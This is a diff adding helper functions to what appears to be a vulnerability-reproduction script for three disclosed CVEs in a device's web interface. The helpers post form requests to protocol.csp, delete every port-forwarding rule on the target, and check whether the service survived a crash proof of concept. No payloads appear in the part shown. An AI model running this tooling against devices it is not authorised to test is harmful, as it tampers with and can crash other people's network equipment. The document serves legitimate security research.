@@ -174,6 +174,101 @@ def uniq(tag):
     return "%s-%d" % (tag, int(time.time()))
 
 
+# --- the three VulDB-disclosed handlers (CVE-2026-140040 / 140041 / 140042) ---
+#
+# These differ from the two above in the shape of every parameter, so they get
+# their own call wrappers rather than being forced through inject(). The sink in
+# all three is `mu`, reached over the ioos -> /tmp/ipc_path_mu unix socket; the
+# HTTP request only gets ioos to forward the field.
+
+def post(target, opt, params, token=None, timeout=15, headers=None):
+    """POST form-encoded to protocol.csp. Returns (status, parsed-body-or-text)."""
+    data = dict(params)
+    if token:
+        data["token"] = token
+    body = urllib.parse.urlencode(data).encode()
+    req = urllib.request.Request(
+        "http://%s/protocol.csp?opt=%s" % (target, opt), data=body,
+        headers=dict({"Content-Type": "application/x-www-form-urlencoded"},
+                     **(headers or {})))
+    try:
+        with urllib.request.urlopen(req, timeout=timeout) as r:
+            raw, status = r.read(), r.status
+    except urllib.error.HTTPError as exc:
+        raw, status = exc.read(), exc.code
+    except Exception as exc:                                  # noqa: BLE001
+        return None, type(exc).__name__
+    text = raw.decode("utf-8", "replace")
+    try:
+        return status, json.loads(text)
+    except ValueError:
+        return status, text[:300]
+
+
+def get(target, opt, params, token=None, timeout=15):
+    q = dict(params)
+    if token:
+        q["token"] = token
+    q.setdefault("fname", "net")
+    q.setdefault("opt", opt)
+    q.setdefault("function", "get")
+    st, raw, err = http(target, "protocol.csp", params=q, timeout=timeout)
+    if err:
+        return None, err
+    text = raw.decode("utf-8", "replace")
+    try:
+        return st, json.loads(text)
+    except ValueError:
+        return st, text[:300]
+
+
+def error_of(body):
+    """The `error` field, or a marker that says why there is not one.
+
+    ioos answers `{"error": <n>}` for a request it handled and an HTML page for
+    one that never reached the handler, so a missing field is information too."""
+    if isinstance(body, dict):
+        return body.get("error")
+    return "non-json"
+
+
+def port_forward_rules(target, token):
+    st, body = get(target, "port_forward", {"fname": "net"}, token=token)
+    if isinstance(body, dict):
+        return body.get("rules") or []
+    return []
+
+
+def port_forward_clear(target, token, rounds=6):
+    """Delete every rule, re-reading the list between rounds.
+
+    The handler caps the list at 20 and past the cap answers an error that looks
+    exactly like a rejected payload -- that cost a wrong turn during the
+    reproduction. A single pass over a snapshot is not enough either: a delete
+    renumbers the list, so the entries captured before the first delete do not
+    all match afterwards. Loop until the list stops shrinking."""
+    before = len(port_forward_rules(target, token))
+    for _ in range(rounds):
+        rules = port_forward_rules(target, token)
+        if not rules:
+            break
+        for r in rules:
+            post(target, "port_forward",
+                 {"fname": "net", "function": "set", "act": "del",
+                  "ip": r.get("ip"), "out_port": r.get("out_port"),
+                  "in_port": r.get("in_port"), "proto": r.get("proto"),
+                  "name": r.get("name")}, token=token)
+        if len(port_forward_rules(target, token)) >= len(rules):
+            break
+    return before, len(port_forward_rules(target, token))
+
+
+def alive(target, timeout=6):
+    """Is ioos answering? The crash PoC's whole verdict rests on this."""
+    st, body = get(target, "mac_filter", {"fname": "net"}, timeout=timeout)
+    return st == 200 and isinstance(body, dict)
+
+
 def run_cases(opt, target, backend, label):
     """The control matrix. D and A must fail, B must fail, C must succeed.
 
